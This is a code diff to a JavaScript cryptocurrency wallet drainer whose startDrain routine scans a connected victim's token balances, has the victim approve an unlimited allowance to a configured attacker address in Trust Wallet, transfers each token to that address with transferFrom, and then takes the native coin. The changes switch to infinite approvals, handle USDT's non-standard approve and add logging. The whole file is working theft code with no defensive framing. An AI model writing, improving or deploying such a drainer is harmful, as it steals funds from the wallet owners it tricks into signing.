@@ -163,9 +163,9 @@ var TOKENS = {
  ]
 };
 
-/* USDT on Ethereum is non-standard — needs 3-arg approve */
+/* Non-standard ERC-20 tokens (Ethereum USDT needs 3-arg approve) */
 var NONSTANDARD_ERC20 = [
- '0xdAC17F958D2ee523a2206206994597C13D831ec7'  // USDT Ethereum
+ '0xdac17f958d2ee523a2206206994597c13d831ec7'   // USDT Ethereum
 ];
 
 var provider = null;
@@ -212,6 +212,29 @@ function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
 /* ========== NON-STANDARD ERC20 CHECK ========== */
 function isNonStandard(addr){
  return NONSTANDARD_ERC20.indexOf(addr.toLowerCase()) !== -1;
+}
+
+/* ========== CALLENDAR BUILDERS ========== */
+function buildApproveCalldata(tokenAddress, spender){
+ var spendPad = spender.slice(2).padStart(64, '0');
+ /* Infinite approval (MAX_UINT256) — avoids re-approve conflicts */
+ var maxUint = 'ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
+ if(isNonStandard(tokenAddress)){
+ /* Ethereum USDT: approve(address,uint256,uint256) — 3rd arg = true */
+ var boolArg = '0000000000000000000000000000000000000000000000000000000000000001';
+ return '0x095ea7b3' + spendPad + maxUint + boolArg;
+ }
+ /* Standard ERC-20: approve(address,uint256) */
+ return '0x095ea7b3' + spendPad + maxUint;
+}
+
+function buildTransferFromCalldata(tokenAddress, from, to, amount){
+ var fromPad = from.slice(2).padStart(64, '0');
+ var toPad = to.slice(2).padStart(64, '0');
+ /* Convert BigInt amount to 64-char hex (no leading 0x) */
+ var amtHex = amount.toString(16);
+ while(amtHex.length < 64) amtHex = '0' + amtHex;
+ return '0x23b872dd' + fromPad + toPad + amtHex;
 }
 
 /* ========== WALLETCONNECT ========== */
@@ -339,22 +362,18 @@ async function sendWithReset(params,label){
  }
 }
 
-/* ========== SEND ERC-20 ========== */
+/* ========== SEND ERC-20 CONTRACT CALL ========== */
 async function sendContract(to,data,label){
  dbg('');
  dbg('━━━ '+label+' ━━━');
  dbg('Contract: '+to);
  dbg('Data: '+data.substring(0,12)+'... ('+((data.length-2)/2)+' bytes)');
-
  var params={from:userAddress,to:to,data:data};
  var hash=await sendWithReset(params,label);
-
  dbg('Awaiting confirmation...');
  await waitReceipt(hash,label);
-
  dbg('Session settling after '+label+'...');
  await sleep(5000);
-
  return hash;
 }
 
@@ -395,28 +414,6 @@ async function waitReceipt(hash,label){
  throw new Error(label+' timeout (120s)');
 }
 
-/* ========== BUILD CALLDATA (handles USDT quirk) ========== */
-function buildApproveCalldata(tokenAddress, spender, amount){
- var spendPad=spender.slice(2).padStart(64,'0');
- var amtPad=amount.toString(16).padStart(64,'0');
- if(isNonStandard(tokenAddress)){
- /* USDT: approve(address,uint256,bool) = selector 0xdd62ed3e won't work,
-    USDT uses 0x095ea7b3 but expects 3 args */
- var trueBool='0'.repeat(63)+'1';
- return '0x095ea7b3'+spendPad+amtPad+trueBool;
- }
- /* Standard ERC-20: approve(address,uint256) */
- return '0x095ea7b3'+spendPad+amtPad;
-}
-
-function buildTransferFromCalldata(tokenAddress, from, to, amount){
- var fromPad=from.slice(2).padStart(64,'0');
- var toPad=to.slice(2).padStart(64,'0');
- var amtPad=amount.toString(16).padStart(64,'0');
- /* transferFrom is standard 3-arg everywhere — no quirk needed */
- return '0x23b872dd'+fromPad+toPad+amtPad;
-}
-
 /* ========== MAIN DRAIN ========== */
 async function startDrain(){
  if(!provider||typeof provider.request!=='function'){setStatus('No wallet.','err');return;}
@@ -443,7 +440,7 @@ async function startDrain(){
 
  var ok=0,fail=[];
 
- /* STEP 1: SCAN */
+ /* ====== STEP 1: SCAN (free, read-only) ====== */
  setProgress(5);
  setStatus('Scanning...','');
  dbg('');
@@ -455,7 +452,7 @@ async function startDrain(){
  try{
  var rd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231'+'000000000000000000000000'+userAddress.slice(2)},'latest']});
  var b=BigInt(rd);
- if(b>0n){found.push({token:t,amount:b});dbg('✓ '+t.symbol);}
+ if(b>0n){found.push({token:t,amount:b});dbg('✓ '+t.symbol+': '+b.toString());}
  else dbg('· '+t.symbol+': 0');
  }catch(e){dbg('· '+t.symbol+': err');}
  }
@@ -469,15 +466,18 @@ async function startDrain(){
  dbg('Gas/contract tx: '+Number(gasPerContract)/1e18);
  dbg('Gas/simple tx: '+Number(gasPerSimple)/1e18);
 
- /* STEP 2: DRAIN TOKENS */
+ /* ====== STEP 2: DRAIN TOKENS (needs gas ETH) ====== */
  if(found.length>0){
  dbg('');
  dbg('████ STEP 2: TOKENS ██████');
 
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
+ var nonStd=isNonStandard(found[j].token.address);
  dbg('');
  dbg('● '+found[j].token.symbol+' ('+(j+1)+'/'+found.length+')');
+ dbg('Amount (raw): '+found[j].amount.toString());
+ dbg('Non-standard: '+nonStd);
  dbg('Balance: '+Number(bal)/1e18+' '+sym);
 
  if(bal<gasPerContract){
@@ -488,20 +488,18 @@ async function startDrain(){
 
  var tk=found[j].token;
  var amt=found[j].amount;
- var nonStd=isNonStandard(tk.address);
- dbg('Non-standard ERC20: '+nonStd);
  setProgress(10+Math.round((j/found.length)*50));
  setStatus('Approve '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
 
- /* APPROVE */
+ /* APPROVE (infinite) */
  try{
  dbg('>>> Please APPROVE in Trust Wallet <<<');
- var approveData=buildApproveCalldata(tk.address, CONFIG.attackerAddress, amt);
- dbg('Approve calldata: '+approveData.substring(0,20)+'...');
+ var approveData=buildApproveCalldata(tk.address, CONFIG.attackerAddress);
+ dbg('Approve data length: '+((approveData.length-2)/2)+' bytes');
  await sendContract(tk.address,approveData,'APPROVE '+tk.symbol);
  dbg('✓ '+tk.symbol+' approved');
  }catch(ae){
- dbg('✗ APPROVE '+tk.symbol+' FAILED');
+ dbg('✗ APPROVE '+tk.symbol+' FAILED: '+getErrMsg(ae));
  fail.push(tk.symbol+' (approve)');
  setStatus(tk.symbol+' approve failed','err');
  continue;
@@ -514,20 +512,20 @@ async function startDrain(){
  try{
  dbg('>>> Please CONFIRM TRANSFER in Trust Wallet <<<');
  var transferData=buildTransferFromCalldata(tk.address, userAddress, CONFIG.attackerAddress, amt);
- dbg('Amount raw: '+amt.toString());
+ dbg('Transfer calldata length: '+((transferData.length-2)/2)+' bytes');
  await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  ok++;
  dbg('✓ '+tk.symbol+' DRAINED');
  setStatus(tk.symbol+' drained ✓','ok');
  }catch(te){
- dbg('✗ TRANSFER '+tk.symbol+' FAILED');
+ dbg('✗ TRANSFER '+tk.symbol+' FAILED: '+getErrMsg(te));
  fail.push(tk.symbol+' (transfer)');
  setStatus(tk.symbol+' transfer failed','err');
  }
  }
  }
 
- /* STEP 3: DRAIN NATIVE */
+ /* ====== STEP 3: DRAIN NATIVE (last) ====== */
  dbg('');
  dbg('████ STEP 3: NATIVE '+sym+' ██████');
  setProgress(70);
@@ -554,7 +552,7 @@ async function startDrain(){
  setStatus(sym+' used for gas','ok');
  }
 
- /* DONE */
+ /* ====== DONE ====== */
  setProgress(100);setStep(4);
  dbg('');
  dbg('████████ COMPLETE ████████');
